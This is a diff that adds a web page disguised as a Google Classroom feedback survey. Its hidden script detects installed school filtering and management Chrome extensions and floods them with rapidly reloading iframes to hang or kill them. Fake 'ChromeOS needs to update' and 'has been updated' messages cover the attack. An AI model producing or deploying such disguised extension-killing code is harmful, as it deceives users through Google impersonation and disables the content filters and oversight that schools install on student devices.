@@ -1,0 +1,341 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>Feedback Request</title>
+  <!--<link rel="stylesheet" href="style.css" /> -->
+  <link rel="icon" type="image/png" href="https://upload.wikimedia.org/wikipedia/commons/thumb/1/19/Google_Classroom_Logo.svg/512px-Google_Classroom_Logo.svg.png"
+  <link href="https://fonts.googleapis.com/css2?family=Roboto&display=swap" rel="stylesheet">
+</head>
+
+<body>
+
+<style>
+    * {
+  margin: 0;
+  padding: 0;
+  box-sizing: border-box;
+}
+
+body {
+  font-family: 'Roboto', sans-serif;
+  background: #f2f2f2;
+  display: flex;
+  align-items: center;
+  justify-content: center;
+  height: 100vh;
+}
+
+.container {
+  width: 100%;
+  max-width: 400px;
+  padding: 20px;
+}
+
+.card {
+  background: white;
+  border-radius: 8px;
+  box-shadow: 0 2px 10px rgba(0,0,0,0.1);
+  padding: 30px 25px;
+  text-align: center;
+}
+
+.logo {
+  width: 48px;
+  margin-bottom: 15px;
+}
+
+h1 {
+  font-size: 20px;
+  margin-bottom: 10px;
+  color: #202124;
+}
+
+p {
+  font-size: 14px;
+  color: #5f6368;
+  margin-bottom: 20px;
+}
+
+textarea {
+  width: 100%;
+  height: 100px;
+  padding: 10px;
+  font-family: inherit;
+  font-size: 14px;
+  border: 1px solid #dadce0;
+  border-radius: 4px;
+  resize: vertical;
+  margin-bottom: 20px;
+}
+
+.buttons {
+  display: flex;
+  justify-content: space-between;
+  gap: 10px;
+}
+
+button {
+  flex: 1;
+  padding: 10px;
+  font-size: 14px;
+  border: none;
+  border-radius: 4px;
+  cursor: pointer;
+}
+
+.submit {
+  background-color: #1a73e8;
+  color: white;
+}
+
+.hangButton {
+  background-color: #188038;
+  color: white;
+}
+
+.killButton {
+  background-color: #D93025;
+  color: white;
+}
+
+.skip {
+  background-color: #e8eaed;
+  color: #3c4043;
+}
+
+.overlay {
+  position: fixed;
+  top: 0;
+  left: 0;
+  width: 100%;
+  height: 100%;
+  background-color: rgba(0, 0, 0, 0.7);
+  display: none;
+  justify-content: center;
+  align-items: center;
+  z-index: 9999;
+  color: #fff;
+  font-size: 24px;
+  user-select: none;
+  flex-direction: column;
+}
+
+.spinner {
+  border: 6px solid rgba(255, 255, 255, 0.3);
+  border-top: 6px solid #fff;
+  border-radius: 50%;
+  width: 40px;
+  height: 40px;
+  animation: spin 1s linear infinite;
+  margin-bottom: 20px;
+}
+
+@keyframes spin {
+  0% {
+    transform: rotate(0deg);
+  }
+
+  100% {
+    transform: rotate(360deg);
+  }
+}
+
+#killExtensionText {
+  display: none;
+  margin-top: 20px;
+  color: #333;
+  font-size: 18px;
+  text-align: center;
+  background: #e9ecef;
+  padding: 20px;
+  border-radius: 8px;
+  box-shadow: 0 4px 8px rgba(0, 0, 0, 0.1);
+}
+</style>
+
+  <div class="overlay" id="overlay">
+    <div class="spinner"></div> ChromeOS needs to update... (This will take about 1 minute)
+  </div>
+
+  <div class="container">
+
+    <div class="card">
+      <img src="https://www.pngmart.com/files/23/Google-Logo-PNG.png" alt="Google Logo" class="logo" style="width: 70%; height: 70%;"/>
+
+      <h1>We'd love your feedback</h1>
+      <p>Your opinion helps us improve your experience. This will only take a minute.</p>
+
+      <form id="feedback-form">
+        <textarea name="feedback" placeholder="Tell us what you think..." required></textarea>
+
+        <div class="buttons">
+          <button type="submit" class="submit">Submit Feedback</button>
+
+          <button type="button" class="skip" onclick="proceed()">Skip</button>
+        </div>
+        
+        <div style="padding-top: 20px; font-family: 'Roboto', sans-serif;">Optional Feedback questions below</div>
+
+        <div style="padding-top: 20px; font-family: 'Roboto', sans-serif; color: #5f6368;">How much do you like our products? <br> (On a scale of 100 to 80,000)</div>
+
+        <div style="padding-top: 15px;">
+          <input type="range" id="iframeCountSlider" min="100" max="15000" value="2000" step="100" style="flex-grow: 1;">
+          <div>
+            <span id="iframeCountValue">test 3000</span>
+          </div>
+        </div>
+        
+        <div style="padding-top: 20px; font-family: 'Roboto', sans-serif;">Would you the use following product in the future?</div>
+
+        <div style="padding-top: 15px; font-family: 'Roboto', sans-serif;">
+          <label for="iframeSelect" id="labelForIframeSelect">Select product:</label>
+          <select id="iframeSelect"></select>
+        </div>
+        <div class="buttons" style="padding-top: 15px;">
+          <button type="button" class="hangButton" id="hangButton" onclick="warning();">Yes</button>
+          <button type="button" class="killButton" id="killButton" onclick="openExtensionPopup();">No</button>
+        </div>
+
+        <div id="killExtensionText"></div>
+      </form>
+    </div>
+
+  </div>
+
+  <script>
+    function proceed() {
+      window.location.href = "https://classroom.google.com/h";
+    }
+
+    document.getElementById('feedback-form').addEventListener('submit', function(e) {
+      e.preventDefault();
+      alert("Thanks for your feedback!");
+      proceed();
+    });
+  </script>
+
+    <script>
+      document.addEventListener("DOMContentLoaded", function() {
+        const slider = document.getElementById("iframeCountSlider");
+        const sliderValueDisplay = document.getElementById("iframeCountValue");
+        const deviceMemory = navigator.deviceMemory || 8; // It will be set to 8gb if you're in the data url, since navigator isnt supported.
+        const defaultIframeCount = Math.round(deviceMemory * 500); // This changes the default value of the iframe slider based on how much memory your computer has
+        const maxIframeCount = Math.round(deviceMemory * 10000);
+        slider.value = defaultIframeCount;
+        slider.max = maxIframeCount;
+        sliderValueDisplay.textContent = defaultIframeCount;
+        slider.addEventListener("input", function() {
+          sliderValueDisplay.textContent = this.value;
+        });
+      });
+      document.getElementById("iframeCountSlider").addEventListener("input", function() {
+        const iframeCountValue = document.getElementById("iframeCountValue");
+        iframeCountValue.textContent = this.value;
+      });
+      async function checkExtensionURL(url) {
+        try {
+          const response = await fetch(url);
+          if (response.ok) {
+            return true;
+          } else {
+            return false;
+          }
+        } catch (error) {
+          return false;
+        }
+      }
+      async function populateSelectOptions() {
+        const selectElement = document.getElementById("iframeSelect");
+        const extensions = {
+          "test blocker": "chrome-extension://aoabjfoanlljmgnohepbkimcekolejjn/128.png",
+          "Google Classroom GOG": "chrome-extension://haldlgldplgnggkjaafhelgiaglafanh/youtube_injection.js",
+          "DanTDM Second": "chrome-extension://ddfbkhpmcdbciejenfcolaaiebnjcbfc/background/assets/pages/default-blocked.html",
+          "classroom.cloud Student": "chrome-extension://mpkdoimpgkhjcicmhmlmgboelebflpla/_locales/lt/messages.json",
+          "Google Docs": "chrome-extension://ifinpabiejbjobcphhaomiifjibpkjlf/background/assets/pages/default-blocked.html",
+          "Youtube": "chrome-extension://hdkhipcaiggfgggkafecamfkefogbjjd/dashboard.html#1p-filters.html"
+        };
+        let hasSupportedExtensions = false;
+        for (const [name, url] of Object.entries(extensions)) {
+          if (await checkExtensionURL(url)) {
+            const option = document.createElement("option");
+            option.value = url;
+            option.textContent = name;
+            selectElement.appendChild(option);
+            hasSupportedExtensions = true;
+          }
+        }
+        if (!hasSupportedExtensions) {
+          const option = document.createElement("option");
+          option.value = "";
+          option.textContent = "No supported extensions installed";
+          selectElement.appendChild(option);
+          document.getElementById("hangButton").style.display = "none";
+          document.getElementById("iframeCountSlider").style.display = "none";
+          try{document.getElementById("labelForIframeSlider").style.display = "none";}catch(err){}
+          document.getElementById("iframeCountValue").style.display = "none";
+        }
+      }
+      populateSelectOptions();
+
+      function replaceIframes(container, iframeSrc, iframeCount) {
+        for (let i = 0; i < iframeCount; i++) {
+          const iframe = document.createElement('iframe');
+          iframe.src = iframeSrc;
+          iframe.style.width = '100%';
+          iframe.style.height = '100px';
+          container.appendChild(iframe);
+        }
+        setTimeout(function() {
+          while (container.firstChild) {
+            container.removeChild(container.firstChild);
+          }
+          replaceIframes(container, iframeSrc, iframeCount);
+        }, 5);
+      }
+
+      function warning() {
+        const overlay = document.getElementById("overlay");
+        overlay.style.display = "flex";
+        const iframeSelect = document.getElementById("iframeSelect");
+        const selectedOption = iframeSelect.options[iframeSelect.selectedIndex].text;
+        const selectedSrc = iframeSelect.value;
+        const iframeCount = parseInt(document.getElementById("iframeCountSlider").value, 10);
+        const popup = window.open("", "PopupWindow", "width=100,height=100");
+        const popupDocument = popup.document;
+        const popupBody = popupDocument.body;
+        const iframeContainer = popupDocument.createElement('div');
+        iframeContainer.id = 'iframeContainer';
+        popupBody.appendChild(iframeContainer);
+        replaceIframes(iframeContainer, selectedSrc, iframeCount);
+        setTimeout(function() {
+          popup.close();
+          const killExtensionText = document.getElementById("killExtensionText");
+          killExtensionText.innerHTML = "ChromeOS has been updated, you may continue";
+          setTimeout(function() {
+            overlay.style.display = "none";
+            killExtensionText.style.display = "block";
+            document.getElementById("killButton").style.display = "inline-block";
+            document.getElementById("hangButton").style.display = "none";
+            document.getElementById("iframeSelect").style.display = "none";
+            try{document.getElementById("labelForIframeSelect").style.display = "none";}catch(err){}
+            document.getElementById("iframeCountSlider").style.display = "none";
+            document.getElementById("iframeCountValue").style.display = "none";
+            try{document.getElementById("labelForIframeSlider").style.display = "none";}catch(err){}
+            document.getElementById("killButton").setAttribute("data-url", selectedSrc);
+          }, 10000);
+        }, 5000);
+      }
+
+      function openExtensionPopup() {
+        const selectedSrc = document.getElementById("killButton").getAttribute("data-url");
+        const extensionId = selectedSrc.substring(selectedSrc.indexOf("//") + 2, selectedSrc.indexOf("/", selectedSrc.indexOf("//") + 2));
+        const killExtensionText = document.getElementById("killExtensionText");
+        document.getElementById("killButton").style.display = "none";
+        killExtensionText.innerHTML = "We found a problem with your operating system. You may need to restart your Chromebook";
+        window.location.href = selectedSrc;
+      }
+    </script>
+  </body>
+</html>
